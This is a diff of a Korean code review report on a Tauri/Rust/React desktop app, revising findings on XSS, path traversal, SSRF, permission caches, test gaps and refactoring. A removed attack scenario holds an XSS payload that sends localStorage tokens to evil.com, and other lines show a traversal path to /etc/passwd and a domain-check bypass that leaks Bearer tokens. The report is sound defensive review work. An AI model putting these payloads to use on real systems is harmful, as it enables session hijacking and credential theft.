@@ -3,556 +3,553 @@
 > **날짜**: 2026-03-24
 > **대상**: `/mnt/d/DEV/KLIC-Works/agent-harness/`
 > **모드**: READ-ONLY (수정 없음, 리포트만)
-> **리뷰어**: Sponte 실험 루프 (security-reviewer + code-reviewer + Explore 에이전트)
-> **참고**: 하드코딩된 API 키/시크릿은 의도된 설계로 확인됨 — 리뷰 대상에서 제외
+> **리뷰어**: Sponte 3에이전트 병렬 (security-reviewer + code-reviewer + Explore)
+> **참고**: 하드코딩된 API 키/시크릿은 의도된 설계 — 리뷰 제외
 
 ## 요약
 
 | 심각도 | 건수 |
 |--------|------|
-| CRITICAL | 4 |
-| HIGH | 11 |
-| MEDIUM | 10 |
-| LOW | 4 |
-| **합계** | **29** |
+| CRITICAL | 3 |
+| HIGH | 10 |
+| MEDIUM | 13 |
+| LOW | 5 |
+| **합계** | **31** |
+
+**판정: WARNING** — CRITICAL은 테스트 부재에 집중. 보안은 이미 양호하게 방어됨.
 
 | 차원 | 점수 | 비고 |
 |------|------|------|
-| 보안 | 5/10 | XSS, Path Traversal, 권한 캐시 변조 |
-| 테스트 | 3/10 | 서비스 계층만 커버, AI 엔진 0%, 프론트엔드 0% |
-| 성능 | 6/10 | clone() 과다, 토큰 추정 부정확 |
-| 아키텍처 | 6/10 | 계층화 양호하나 거대 파일 5개, API 중복 |
-| 코드 품질 | 5/10 | unwrap() 남용, 날짜 로직 중복 |
-| **종합** | **5.0/10** | |
+| 보안 | 7/10 | DOMPurify 적용, Path Traversal 방어, 서버 측 권한 검증. SSRF/권한캐시 MEDIUM만 |
+| 테스트 | 3/10 | 서비스 계층 80% 커버. AI 엔진 0%, 프론트엔드 0%, chat.rs 0% |
+| 성능 | 6/10 | 토큰 추정 부정확, clone() 과다, SSE 비효율 |
+| 아키텍처 | 6/10 | 계층화 양호. 거대 파일 5개, API 중복, create_client 중복 |
+| 코드 품질 | 5/10 | unwrap() 남용 7건, 날짜 로직 중복, shell date 사용 |
+| **종합** | **5.4/10** | |
 
 ---
 
 ## 1. 보안 (Security)
 
-### CRITICAL-01: dangerouslySetInnerHTML XSS 취약점
+### MEDIUM-01: 권한 캐시 클라이언트 사이드 변조 가능
 
-**파일**: `src-ui/src/App.jsx` (153행, 185행)
-**카테고리**: XSS (CWE-79)
-
-```jsx
-<div dangerouslySetInnerHTML={{ __html: content }} />
-<div dangerouslySetInnerHTML={{ __html: c.content || '' }} />
-```
-
-DOMPurify 등 입력 정제 라이브러리 미사용. `package.json`에 sanitization 의존성 없음.
-
-**공격 시나리오**: 피드백/게시물에 `<img src=x onerror="fetch('evil.com?t='+localStorage.token)">` 삽입 → 다른 사용자 토큰 도용.
-
-**영향**: 저장형 XSS로 세션 하이재킹 가능
-**제안**: DOMPurify 즉시 도입. `dangerouslySetInnerHTML` 사용처 전수 조사.
-
----
-
-### CRITICAL-02: Path Traversal — read_file 커맨드에 경로 검증 없음
-
-**파일**: `src-tauri/src/commands/files.rs` (54행)
-**카테고리**: Path Traversal (CWE-22)
+**파일**: `src/permission.rs:97-104`
+**카테고리**: Insecure Trust Boundary (CWE-602)
 
 ```rust
-pub async fn read_file(path: String) -> Result<FileInfo, String> {
-    let file_path = std::path::Path::new(&path);
-    if !file_path.exists() { ... }
-    // 경로 검증 없이 임의 파일 읽기
-```
-
-Tauri IPC로 프론트엔드에서 임의 경로 전달 가능. XSS와 결합 시 시스템 파일 읽기 공격.
-10MB 크기 제한만 있고 경로 제한 없음.
-
-**영향**: `../../etc/passwd`, `C:\Users\*\AppData\*` 등 시스템 파일 읽기
-**제안**: canonicalize() 후 허용 디렉토리 검증:
-```rust
-let canonical = file_path.canonicalize().map_err(|e| e.to_string())?;
-if !canonical.starts_with(allowed_base_dir) {
-    return Err("Access denied".to_string());
+pub fn save(&self, profile_name: &str) -> Result<(), config::ConfigError> {
+    let perms_dir = dir.join("permissions");
+    fs::write(perms_dir.join(format!("{profile_name}.json")), body)?;
+    // 파일 권한 설정 없음 (auth.rs는 0o600 설정하는데 여기는 누락)
 }
 ```
 
+`~/.config/works/permissions/{profile}.json` 수동 편집으로 `is_admin: true` 가능.
+
+**완화 요소**: GUI(Tauri)는 `tools/mod.rs:187`에서 매번 서버 API로 실시간 권한 검증. CLI 경로만 캐시 의존.
+**제안**: `save()`에 0o600 파일 권한 추가. 캐시 TTL(1시간) 도입. 장기적으로 HMAC 서명.
+
 ---
 
-### CRITICAL-03: AI 엔진 테스트 완전 부재 (Monica/OpenAI/Claude)
+### MEDIUM-02: 아바타 URL SSRF — 도메인 매칭 우회 가능
 
-**파일**: `src-tauri/src/ai/monica.rs` (~600줄), `openai.rs` (~400줄), `claude.rs`, `commands/chat.rs` (~400줄)
-**카테고리**: 테스트 커버리지
+**파일**: `src-tauri/src/commands/auth.rs:230-249`
+**카테고리**: SSRF (CWE-918)
 
-| 모듈 | 라인 | 테스트 커버리지 |
-|------|------|---------------|
-| monica.rs | ~600 | **0%** |
-| openai.rs | ~400 | **0%** |
-| claude.rs | 미확인 | **0%** |
-| chat.rs | ~400+ | **0%** |
+```rust
+let is_internal = url.contains("klic.co.kr") || url.contains("klic.kr") || !url.starts_with("http");
+let mut req = reqwest::Client::new().get(&url);
+if is_internal {
+    req = req.header("Authorization", format!("Bearer {}", c.token()));
+}
+```
+
+`evil-klic.co.kr`이나 `klic.co.kr.evil.com`이 `contains()`를 통과 → Bearer 토큰 유출.
+
+**완화 요소**: avatar URL은 서버 API 응답에서 제공 (공격자가 서버를 침해해야 함). 데스크톱 앱이라 SSRF 영향 범위 좁음.
+**제안**: URL 파싱 기반 도메인 검증:
+```rust
+let parsed = url::Url::parse(&url).ok();
+let is_internal = parsed.map_or(false, |u| {
+    u.host_str().map_or(false, |h| h.ends_with(".klic.co.kr") || h == "klic.co.kr")
+});
+```
+
+---
+
+### LOW-01: XSS (dangerouslySetInnerHTML) — 이미 DOMPurify 방어
+
+**파일**: `src-ui/src/App.jsx:155, 187`
+
+```jsx
+dangerouslySetInnerHTML={{ __html: DOMPurify.sanitize(content) }}
+```
+
+15행에서 `import DOMPurify from 'dompurify'` 확인. 모든 사용처에서 `sanitize()` 적용.
+**잔여 위험**: DOMPurify 0-day, 피싱 링크(`<a href>` 허용). 현재 안전.
+
+---
+
+### LOW-02: Path Traversal (read_file) — 이미 canonicalize + 화이트리스트 방어
+
+**파일**: `src-tauri/src/commands/files.rs:61-78`
+
+```rust
+let canonical = file_path.canonicalize()?;
+let allowed = vec![std::env::temp_dir(), dirs::home_dir(), dirs::document_dir(), dirs::download_dir()];
+if !allowed.iter().any(|d| canonical.starts_with(d)) {
+    return Err("접근이 허용되지 않는 경로입니다".to_string());
+}
+```
+
+**잔여 위험**: `home_dir()` 포함으로 `~/.ssh/` 접근 가능. 민감 디렉토리 블랙리스트 추가 고려.
+
+---
+
+### LOW-03: 경영지원 도구 권한 — 서버 측 검증 이미 존재
+
+**파일**: `src-tauri/src/tools/mod.rs:187-219`
+
+`check_tool_permission()`이 management 도구 실행 전 `/auth/user` API로 실시간 권한 검증. 개인 조회(`my_dining` 등)는 검사 건너뜀 (합리적).
+
+---
+
+### LOW-04: 디버그 빌드 세션 토큰 — 현재 직접 출력 없음
+
+**파일**: `src-tauri/src/ai/monica.rs:11-16`
+
+`debug_log!` 매크로는 `#[cfg(debug_assertions)]` 가드. 토큰이 직접 출력되는 코드 미발견.
+**제안**: `MonicaSession`의 `Debug` derive를 커스텀 구현하여 token 필드 마스킹 (예방적).
+
+---
+
+## 2. 테스트 커버리지 (Testing)
+
+### CRITICAL-01: AI 엔진 테스트 완전 부재
+
+**파일**: `src-tauri/src/ai/` 전체
+
+| 모듈 | 줄 수 | 커버리지 |
+|------|-------|---------|
+| monica.rs | 583 | **0%** |
+| openai.rs | 568 | **0%** |
+| claude.rs | 522 | **0%** |
+| chat.rs | 350 | **0%** |
 | context.rs | 부분 인라인 | ~30% |
 
 SSE 스트리밍, 도구 호출 반복 루프(MAX_TOOL_ITERATIONS=5), 모드별 프롬프트 라우팅 — 모두 미검증.
 
-**영향**: 핵심 비즈니스 로직(AI 대화)이 테스트 없음. 회귀 버그 감지 불가.
-**제안**: wiremock + tokio-test로 SSE 목 서버 구축. chat.rs 모드별 시나리오 테스트 작성.
+**영향**: 핵심 비즈니스 로직(AI 대화)의 회귀 버그 감지 불가
+**wiremock 한계**: SSE 청크 응답 모킹 불가 → 별도 테스트 하네스 필요
+**제안**: tokio-test + 커스텀 SSE 목 서버 구축. chat.rs 모드별 시나리오 테스트.
 
 ---
 
-### CRITICAL-04: chat.rs 통합 테스트 부재 — 도구 반복 루프
+### CRITICAL-02: 프론트엔드 테스트 완전 부재
 
-**파일**: `src-tauri/src/commands/chat.rs`
-**카테고리**: 테스트 커버리지
+**파일**: `src-ui/` 전체
 
-도구 호출 루프(최대 5회 반복)가 미테스트:
-1. tool_call 응답 파싱
-2. execute_tool() 호출
-3. 결과를 메시지 히스토리에 추가
-4. 재전송
+vitest/jest 미설정. React Testing Library 미설치. E2E 프레임워크 없음.
+`ChatWindow.jsx`의 로직(토큰 추정, 날짜 포맷, 파일 타입 감지, 입력 히스토리) 미검증.
 
-**영향**: 도구 호출 실패, 무한 루프, 메시지 순서 오류 등 미검증
-**제안**: 모드별(works, code_review, free_chat) 시나리오 테스트 필수.
+**제안**: Vitest + React Testing Library 도입. `formatMessageTime`, `estimateTokens`, `detectFileType` 유닛 테스트.
 
 ---
 
-## 2. 에러 처리 (Error Handling)
+### CRITICAL-03: useChat Hook 경쟁 조건
 
-### HIGH-01: API 키 평문 저장 (파일 권한 미설정)
-
-**파일**: `src-tauri/src/commands/auth.rs` (32-41행)
-**카테고리**: Insecure Storage (CWE-312)
-
-```rust
-fn save_api_key_to_file(provider: &str, key: &str) -> Result<(), String> {
-    keys.insert(provider.to_string(), key.to_string());
-    let json = serde_json::to_string_pretty(&keys).map_err(|e| e.to_string())?;
-    std::fs::write(&path, json).map_err(|e| e.to_string())?  // 권한 설정 없음
-}
-```
-
-`~/.config/works/api_keys.json`에 평문 저장. 파일 권한(0600) 미설정.
-
-**영향**: 동일 머신의 다른 프로세스/사용자가 API 키 읽기 가능
-**제안**: OS 크레덴셜 매니저 사용 또는 최소한 `fs::set_permissions(path, 0o600)`.
-
----
-
-### HIGH-02: 권한 캐시 클라이언트 사이드 변조 가능
-
-**파일**: `src/permission.rs` (97-103행)
-**카테고리**: Insecure Trust Boundary (CWE-602)
-
-```rust
-fs::write(perms_dir.join(format!("{profile_name}.json")), body)?;
-```
-
-`~/.config/works/permissions/{profile}.json` 수동 편집으로 `is_admin: true` 설정 가능 → CLI 권한 체크 우회.
-
-**영향**: CLI 권한 시스템이 advisory-only. `check_command`(176행)에서 `if self.is_admin { return Ok(()) }`.
-**제안**: 서버 서명 토큰(HMAC/JWT) 도입. 캐시 무결성 검증.
-
----
-
-### HIGH-03: 경영지원 통계 도구 권한 검사 없음
-
-**파일**: `src-tauri/src/tools/management.rs`
-**카테고리**: Broken Access Control (CWE-862)
-
-management 도구(엔진오일, 휴일근무, 식대, 복지, 휴가 통계)가 로컬 권한 검사 없이 API 호출.
-AI가 자연어 요청만으로 민감 HR 데이터 조회 가능.
-
-**영향**: 인증된 사용자 누구나 "전 직원 휴가 현황 보여줘"로 접근 가능 (백엔드 권한에 의존)
-**제안**: `is_executive || is_support_admin || is_admin` 검사 추가. 방어적 심층 구조.
-
----
-
-### HIGH-04: Monica 세션 토큰 디버그 파일 노출
-
-**파일**: `src-tauri/src/ai/monica.rs` (497-503행)
-**카테고리**: Sensitive Data Exposure (CWE-200)
-
-```rust
-if cfg!(debug_assertions) {
-    let _ = std::fs::write(std::env::temp_dir().join("monica_last_request.json"), &body_str);
-}
-```
-
-디버그 빌드에서 세션 토큰 포함 요청 전체를 temp 파일에 평문 저장.
-
-**영향**: 개발 환경에서 세션 토큰 노출
-**제안**: `secrecy::Secret<String>` 도입. 디버그 로그에서 토큰 마스킹.
-
----
-
-### HIGH-05: useChat 경쟁 조건 — 메시지 순서 보장 안 함
-
-**파일**: `src-ui/src/hooks/useChat.js`
-**카테고리**: Race Condition
+**파일**: `src-ui/src/hooks/useChat.js:8-40`
 
 ```javascript
 const gen = ++generationRef.current;
 const isStale = () => generationRef.current !== gen;
 ```
 
-동시 요청 시 응답 도착 순서에 따라 메시지 순서 뒤바뀜 가능.
+**재현 시나리오**:
+1. 메시지 A 전송 (gen=1) → 네트워크 지연
+2. 즉시 `resetChat()` 호출 → `generationRef.current++` (gen=2)
+3. A 응답 도착 → `isStale()` 감지 → 콜백 무시
+4. 하지만 `setIsStreaming(false)`도 호출 안 됨 → **UI가 영원히 로딩 상태**
 
-**영향**: 사용자 혼란, 대화 맥락 손실
-**제안**: 요청 ID/시퀀스 번호 도입. 큐잉 메커니즘.
-
----
-
-### HIGH-06: 메시지 처리 시 과도한 clone()
-
-**파일**: `src-tauri/src/ai/context.rs`, `monica.rs` (296-297행), `openai.rs` (259행)
-**카테고리**: 성능
-
-```rust
-// context.rs — 메시지마다 deep clone
-kept.push((*msg).clone());
-
-// monica.rs — 헤더마다 clone
-("X-Api-Key".into(), session.token.clone()),
-```
-
-장문 대화(>10K 토큰) 시 truncate_messages() 호출마다 O(n²) 복사.
-
-**영향**: 메모리 사용량 증가, 응답 지연
-**제안**: `Cow<'_, Message>` 또는 `Arc<Message>` 사용. 헤더는 `&str` 참조.
+**제안**: resetChat에서 진행 중 스트림 명시적 정리. AbortController 패턴 도입.
 
 ---
 
-### HIGH-07: SSRF 위험 — 아바타 URL에 Bearer 토큰 전송
+### 테스트 커버리지 현황
 
-**파일**: `src-tauri/src/commands/auth.rs` (226-241행)
-**카테고리**: SSRF (CWE-918)
-
-```rust
-let url = if path.starts_with("http") { path.to_string() }
-          else { format!("{}{path}", c.base_url()) };
-```
-
-API 응답의 `avatar.thumb_url`이 외부 URL이면 Bearer 토큰이 공격자 서버로 전송됨.
-
-**영향**: Bearer 토큰 유출, 내부 네트워크 스캔
-**제안**: URL 도메인 허용 목록(`*.klic.co.kr`). 외부 URL에 auth 헤더 미전송.
+| 모듈 | 테스트 | 상태 |
+|------|--------|------|
+| CLI 파싱 | test_cli.rs | ✅ |
+| 권한/가드레일/안전 | test_permission/guardrail/safety.rs | ✅ |
+| 포매터/설정 | test_formatter/config.rs | ✅ |
+| 결재 서비스 | test_approval*.rs | ✅ |
+| 캘린더/할일/사용자/알림/계약 | test_*_service.rs | ✅ |
+| 인증/HTTP | test_casdoor/transport.rs | ✅ |
+| **Monica/OpenAI/Claude 엔진** | — | **❌ 0%** |
+| **chat.rs (대화 루프)** | — | **❌ 0%** |
+| **프론트엔드 전체** | — | **❌ 0%** |
 
 ---
 
 ## 3. 아키텍처 (Architecture)
 
-### HIGH-08: unwrap() 남용 — 프로덕션 코드 panic 위험
+### HIGH-01: approval.rs 거대 파일 — 2,044줄
 
-**파일 및 위치**:
+**파일**: `src/services/approval.rs`
 
-| 파일 | 라인 | 코드 | 위험 |
-|------|------|------|------|
-| `src/services/calendar.rs` | 86-106 | `NaiveDate::from_ymd_opt(y, m, 1).unwrap()` | 잘못된 월(0, 13) → panic |
-| `src/services/todo.rs` | 274, 414 | `map_todo_command(command)?.unwrap()` | None → panic |
-| `src-tauri/src/tools/approval.rs` | 145 | `org_id.unwrap()` | None → panic |
-| `src/services/todo.rs` | 911 | `sem.acquire().await.unwrap()` | Semaphore closed → panic |
-| `src/services/user.rs` | 362 | `sem.acquire().await.unwrap()` | 동일 |
-| `src/services/calendar.rs` | 325 | `sem.acquire().await.unwrap()` | 동일 |
-| `src/services/organization.rs` | 279 | `sem.acquire().await.unwrap()` | 동일 |
+단일 파일에 매핑(800줄) + 디스패처 + 비즈니스 로직 + 유틸리티 혼재.
 
-**영향**: 런타임 panic → Tauri 앱 크래시 또는 CLI 비정상 종료
-**제안**: `.ok_or_else(|| anyhow!("descriptive error"))?` 또는 `.expect("reason")`으로 교체.
+**제안**: 3파일 분할:
+```
+services/approval/
+  mod.rs        — handle_approval_command (디스패처)
+  mapping.rs    — map_approval_command (800줄 매핑)
+  handlers.rs   — approve/reject/stale/stats 비즈니스 로직
+```
 
 ---
 
-### HIGH-09: 거대 파일 5개 — 유지보수성 저하
+### HIGH-02: cli.rs 거대 파일 — 1,696줄
 
-| 파일 | 라인 | 문제 |
-|------|------|------|
-| `src/services/approval.rs` | 2,044 | 복잡한 비즈니스 로직, 테스트/리뷰 어려움 |
-| `src/cli.rs` | 1,696 | 선언적(clap) 구조이나 분할 필요 |
-| `src/services/todo.rs` | 1,271 | 복잡한 비즈니스 로직 |
-| `src/services/calendar.rs` | 1,148 | 날짜 계산 중복 패턴 |
-| `src-ui/src/components/ChatWindow.jsx` | 1,105 | UI 메가 컴포넌트 |
+**파일**: `src/cli.rs`
 
-**제안**:
-- `cli.rs` → `cli/approval.rs`, `cli/todo.rs` 등 도메인별 분할
-- `ChatWindow.jsx` → `StarterPrompts`, `ContextIndicator`, `DateSeparator`, `TypingIndicator` 추출
-- `approval.rs` → 도메인 로직과 포매팅 분리
+15개 도메인 커맨드 enum 단일 파일. `ApprovalCommands` enum만 147개 변형(222~647줄).
 
----
-
-### HIGH-10: CLI/Tauri 도구 모듈 API 중복 — 드리프트 위험
-
-**파일**: `src/services/approval.rs` vs `src-tauri/src/tools/approval.rs`
-
-CLI의 `list_pending_approvals()`와 Tauri의 `execute_list()`가 동일 API를 호출하되 응답 포매팅이 다름.
-12개 도메인 모듈(approval, todo, calendar, board, project 등) 모두 동일 패턴.
-
-**영향**: 한쪽만 수정하면 드리프트 발생. 현재도 필드 이름/필터링이 미세하게 다를 수 있음.
-**제안**: 공통 API 호출 레이어를 `services/`에 통합하고, CLI와 Tauri가 포매팅만 분리.
+**제안**: `cli/mod.rs` + 도메인별 모듈:
+```
+cli/
+  mod.rs          — Cli struct, Commands enum
+  approval.rs     — ApprovalCommands (147 변형)
+  todo.rs         — TodoCommands
+  ...
+```
 
 ---
 
-### HIGH-11: TransportError → anyhow 변환 시 구조 정보 손실
+### HIGH-03: ChatWindow.jsx 거대 컴포넌트 — 1,105줄
 
-**파일**: `src/transport/error.rs` → Tauri 도구 핸들러들
-**카테고리**: 에러 처리
+**파일**: `src-ui/src/components/ChatWindow.jsx`
 
-CLI는 `TransportError` (thiserror)로 구조화된 에러(status code, API 에러 상세) 제공.
-Tauri 쪽에서 `?`로 anyhow 변환 시 구조 정보 소실 → 사용자에게 "something failed" 수준 에러.
+데이터 상수(100줄) + 유틸리티 + 4개 서브컴포넌트 + 메인 컴포넌트가 한 파일.
 
-**제안**: Tauri 핸들러에서 `TransportError::Api(e)` 매칭하여 status code + 한국어 메시지 제공.
+**제안**: 5파일 분할:
+```
+components/chat/
+  ChatWindow.jsx       — 메인 (470줄)
+  StarterPrompts.jsx   — 스타터 UI (250줄)
+  ContextIndicator.jsx — 토큰 사용량 (120줄)
+  TypingIndicator.jsx
+  promptData.js        — PROMPT_LIBRARY, WORKS_STARTERS
+```
 
 ---
 
-## 4. 성능 (Performance)
+### HIGH-04: map_approval_command 보일러플레이트 — 800줄 반복
 
-### MEDIUM-01: 토큰 추정 극도로 부정확
+**파일**: `src/services/approval.rs:76-887`
 
-**파일**: `src-tauri/src/ai/context.rs`
-**카테고리**: 기능 정확도
+60+ match arm이 동일 구조 반복.
 
+**제안**: 헬퍼 함수로 ~500줄 축소:
 ```rust
-pub fn estimate_tokens(text: &str) -> usize {
-    text.len() / 3  // UTF-8 바이트 ÷ 3
+fn simple_get(path: &str) -> Option<ApiCommands> {
+    Some(ApiCommands::Get(ApiRequestArgs {
+        path: path.to_string(), query: Vec::new(),
+        headers: Vec::new(), body: None, method: None, read_only: false,
+    }))
+}
+// 사용: ApprovalCommands::List => Ok(simple_get("/approval/undecided")),
+```
+
+---
+
+### HIGH-05: create_client 4곳 중복
+
+**파일**: `src/services/approval.rs:928`, `todo.rs:279`, `calendar.rs:216`, `contract.rs:115`
+
+모든 구현이 동일:
+```rust
+fn create_client(cli: &Cli) -> Result<TransportClient> {
+    let config = Config::load()?;
+    let resolved = config.resolve_auth(cli.token.as_deref(), cli.profile.as_deref())?;
+    let token = resolved.token.ok_or_else(|| anyhow!("No API token"))?;
+    TransportClient::new(&resolved.base_url, &token).map_err(|e| anyhow!(e.to_string()))
 }
 ```
 
-한국어는 UTF-8 3바이트/글자 → 1글자 = 1토큰으로 추정. 실제 토크나이저와 30-50% 오차.
-
-**영향**: 컨텍스트 윈도우 관리 부정확 → 메시지 잘림 또는 API 토큰 초과 에러
-**제안**: `tiktoken-rs` (OpenAI) 또는 `cl100k_base` 토크나이저 도입.
+**제안**: `Cli` impl 메서드로 통합 → `cli.create_client()`.
 
 ---
 
-### MEDIUM-02: blocking + async reqwest 혼용
+### HIGH-06: CLI vs Tauri API 로직 중복
 
-**파일**: `Cargo.toml` — `reqwest = { features = ["blocking", "json", "rustls-tls"] }`
-**카테고리**: 아키텍처
+CLI `services/approval.rs`의 `list_pending_approvals()`와 Tauri `tools/approval.rs`의 `execute_list()`가 동일 API를 별도 구현. 12개 도메인 모두 동일 패턴.
 
-CLI (`src/services/`)는 blocking, Tauri (`src-tauri/`)는 async. 같은 workspace에서 두 모드 공존.
-
-**영향**: blocking 호출이 Tauri async 런타임에서 실행되면 스레드 풀 고갈 위험
-**제안**: CLI와 Tauri의 reqwest 의존성 분리. 또는 CLI도 async 전환.
+**제안**: `services/` 순수 API 함수를 Tauri tools에서 직접 호출.
 
 ---
 
-### MEDIUM-03: SSE 청크 처리 — String 연결 비효율
+## 4. 에러 처리 (Error Handling)
 
-**파일**: `src-tauri/src/ai/openai.rs` (239-320행)
-**카테고리**: 성능
+### HIGH-07: unwrap() panic 위험 — 7건
+
+| 파일 | 라인 | 코드 | 위험 |
+|------|------|------|------|
+| `services/calendar.rs` | 86-106 | `NaiveDate::from_ymd_opt(y, m, 1).unwrap()` | `--month 0/13` → panic |
+| `services/todo.rs` | 274 | `map_todo_command(command)?.unwrap()` | 새 커맨드 추가 시 panic |
+| `services/approval.rs` | 1852 | `.unwrap()` | 동일 패턴 |
+| `tools/approval.rs` | 145 | `org_id.unwrap()` | None → panic |
+| `services/user.rs` | 362 | `sem.acquire().await.unwrap()` | Semaphore closed → panic |
+| `services/todo.rs` | 911 | 동일 | 동일 |
+| `services/calendar.rs` | 325 | 동일 | 동일 |
+
+**제안**: calendar.rs는 입력 검증 추가 + `ok_or_else`. 나머지는 `expect("reason")` 또는 `ok_or_else`.
+
+---
+
+### HIGH-08: shell `date` 커맨드 사용 — 크로스 플랫폼 실패
+
+**파일**: `src/services/approval.rs:963-968`, `src/guardrail.rs:183`
 
 ```rust
-let mut tool_accumulators: HashMap<u64, ToolCallAccumulator> = HashMap::new();
-// 매 청크: push_str로 문자열 누적 → O(n) 재할당
+std::process::Command::new("date").arg("+%Y-%m-%d").output()
 ```
 
-**영향**: 수백 청크 × 문자열 재할당 → 스트리밍 지연
-**제안**: `BytesMut` 또는 `String::with_capacity()` 사전 할당.
+`chrono` 크레이트가 이미 의존성에 있음. Windows에서 `date` 형식 다름.
+
+**제안**:
+```rust
+fn days_elapsed_from(created_at: &str) -> Option<i64> {
+    let created = NaiveDate::parse_from_str(&created_at[..10], "%Y-%m-%d").ok()?;
+    Some((chrono::Local::now().date_naive() - created).num_days())
+}
+```
 
 ---
 
-### MEDIUM-04: 감사 로그 크기 제한 없음
+### HIGH-09: TransportError → anyhow 변환 시 정보 손실
 
-**파일**: `src/guardrail.rs` (141-153행)
-**카테고리**: Resource Management (CWE-779)
-
-`~/.works/audit.log`에 무제한 append. 로테이션 없음. 사용자가 변조/삭제 가능.
-
-**영향**: 디스크 공간 고갈, 감사 추적 무결성 없음
-**제안**: 최대 10MB + 5 로테이션. HMAC 체인으로 변조 감지.
-
----
-
-### MEDIUM-05: Shell 커맨드 사용 (date)
-
-**파일**: `src/guardrail.rs` (182-196행)
-**카테고리**: 코드 품질
+**파일**: `src/services/approval.rs:934-935`
 
 ```rust
-std::process::Command::new("date").arg("+%Y-%m-%d %H:%M:%S").output()
+TransportClient::new(&resolved.base_url, &token)
+    .map_err(|err| anyhow::anyhow!(err.to_string()))  // 구조 정보 소실
 ```
 
-`chrono` 크레이트가 이미 의존성에 있음. Windows에서 `date` 동작 다름.
-
-**영향**: 크로스 플랫폼 비호환
-**제안**: `chrono::Local::now().format(...)` 사용.
+`TransportError`는 `thiserror::Error` 구현. `.to_string()` 대신 `?` 연산자로 자동 변환 가능.
 
 ---
 
-### MEDIUM-06: contextWindow 하드코딩
+### HIGH-10: SettingsModal API 키 보안
 
-**파일**: `src-tauri/src/ai/monica.rs` (81행)
-**카테고리**: 설정 관리
+**파일**: `src-ui/src/components/SettingsModal.jsx:108-127`
 
-모델별 컨텍스트 윈도우가 기본값 200,000으로 고정. 실제 모델 한계와 불일치 가능.
+```javascript
+if (apiKey.trim()) {
+    await onSaveApiKey(provider, apiKey.trim());  // 평문 IPC 전송
+    setKeyStatus(prev => ({ ...prev, [provider]: true }));
+}
+setApiKey('');  // 메모리에 잔존 가능 (GC 지연)
+```
 
-**영향**: 과도한 컨텍스트 전송 → API 비용 증가 또는 에러
-**제안**: 모델별 컨텍스트 윈도우 매핑 테이블.
+DevTools에서 React state 접근 가능. IPC 평문 전송.
+**제안**: 최소한 state 초기화 즉시 수행. 장기적으로 암호화 저장.
 
 ---
 
-### MEDIUM-07: 날짜 범위 로직 중복 (calendar.rs)
+## 5. 성능 (Performance)
 
-**파일**: `src/services/calendar.rs` (82-109행)
-**카테고리**: 코드 중복
+### MEDIUM-03: 토큰 추정 극도로 부정확
 
-`this_month()`와 `next_month()`에 거의 동일한 월 경계 계산 로직 (12월 edge case 포함).
+**파일**: `src-tauri/src/ai/context.rs:3-5`
 
-**제안**: `fn month_range(year: i32, month: u32) -> (NaiveDate, NaiveDate)` 헬퍼 추출.
+```rust
+pub fn estimate_tokens(text: &str) -> usize {
+    text.len() / 3
+}
+```
+
+한국어: 실제 1-1.5자/토큰 → `len/3`은 약 2배 과다추정. 영문: 4-5자/토큰 → 과소평가.
+**제안**: `tiktoken-rs` 도입.
+
+---
+
+### MEDIUM-04: SSE 스트리밍 메모리 비효율
+
+**파일**: `src-tauri/src/ai/monica.rs:230-300`, `openai.rs:190-250`
+
+매 청크마다 `String::from_utf8_lossy()` → String 할당, `chunk_text.clone()`, tool_calls Vec clone.
+
+**제안**: `BytesMut` 버퍼, `String::with_capacity()` 사전 할당.
+
+---
+
+### MEDIUM-05: Tool Accumulator React 리렌더 오버헤드
+
+**파일**: `src-ui/src/hooks/useChat.js:42-73`
+
+tool 호출 10개 이상 시 매 이벤트마다 `[...toolCalls]` 전체 복사 → ToolCallCard 모두 리렌더.
+
+**제안**: 불변 데이터 구조 또는 개별 tool 상태 관리.
+
+---
+
+### MEDIUM-06: 감사 로그 크기 제한 없음
+
+**파일**: `src/guardrail.rs:141-153`
+
+`~/.works/audit.log` 무제한 append. 로테이션 없음.
+
+**제안**: 최대 10MB + 5 로테이션.
+
+---
+
+### MEDIUM-07: 날짜 범위 로직 중복
+
+**파일**: `src/services/calendar.rs:82-108`
+
+`this_month()`와 `next_month()` 월 경계 계산 동일.
+
+**제안**: `fn month_range(y: i32, m: u32) -> Result<(NaiveDate, NaiveDate)>` 추출.
 
 ---
 
 ### MEDIUM-08: 파일 타입 감지 Rust/JS 중복
 
-**파일**: `src-tauri/src/commands/files.rs` (78-88행) + `src-ui/src/components/ChatWindow.jsx` (606-627행)
-**카테고리**: 코드 중복
+**파일**: `src-tauri/src/commands/files.rs:97-107` + `src-ui/src/components/ChatWindow.jsx:616-627`
 
-양쪽이 독립적으로 파일 확장자 → 타입 매핑 유지. 한쪽 수정 시 드리프트.
+독립 관리 → 드리프트 위험.
 
-**제안**: 프론트엔드가 백엔드의 `read_file` 응답 `file_type` 필드를 사용하도록 통일.
-
----
-
-### MEDIUM-09: 프론트엔드 테스트 완전 부재
-
-**파일**: `src-ui/` 전체
-**카테고리**: 테스트 커버리지
-
-`src-ui/` 디렉토리에 테스트 파일 0개. `ChatWindow.jsx`의 로직(토큰 추정, 날짜 포맷, 파일 타입 감지, 입력 히스토리 네비게이션)이 미검증.
-
-**제안**: `formatMessageTime`, `toKSTDate`, `estimateTokens`, `detectFileType` 유닛 테스트. `StarterPrompts` 컴포넌트 테스트.
+**제안**: Rust 측을 source of truth로. Tauri command로 JS에서 호출.
 
 ---
 
-### MEDIUM-10: 렌더 스코프 내 상수 재생성
+### MEDIUM-09: reqwest "blocking" feature 불필요
 
-**파일**: `src-ui/src/components/ChatWindow.jsx` (195행)
-**카테고리**: 성능
+**파일**: `Cargo.toml:21`
 
-`PERSON_PROMPTS` 객체가 `StarterPrompts` 컴포넌트 내부에서 매 렌더마다 재생성.
+`blocking` 미사용. `oauth2`의 `reqwest-blocking`이 별도 선언.
+
+**제안**: `blocking` 제거 후 빌드 테스트. 바이너리 크기 감소.
+
+---
+
+### MEDIUM-10: body_json mutation 타입 미검증
+
+**파일**: `src/services/approval.rs:1778-1823`
+
+```rust
+let mut body_json: serde_json::Value = serde_json::from_str(body_str)?;
+body_json["approvalLine"] = ...;  // Object 아니면 무시됨
+```
+
+**제안**: `if !body_json.is_object() { bail!("body는 JSON 객체여야 합니다") }`.
+
+---
+
+### MEDIUM-11: contextWindow 하드코딩
+
+**파일**: `src-tauri/src/ai/monica.rs:81`
+
+모델별 컨텍스트 윈도우 기본값 200,000 고정.
+
+**제안**: 모델별 매핑 테이블.
+
+---
+
+### MEDIUM-12: system prompt format!() 비효율
+
+**파일**: `src-tauri/src/commands/chat.rs:85-120`
+
+매 대화마다 ~2000자 시스템 프롬프트를 `format!()` 재생성. 도메인 매핑 상수화 가능.
+
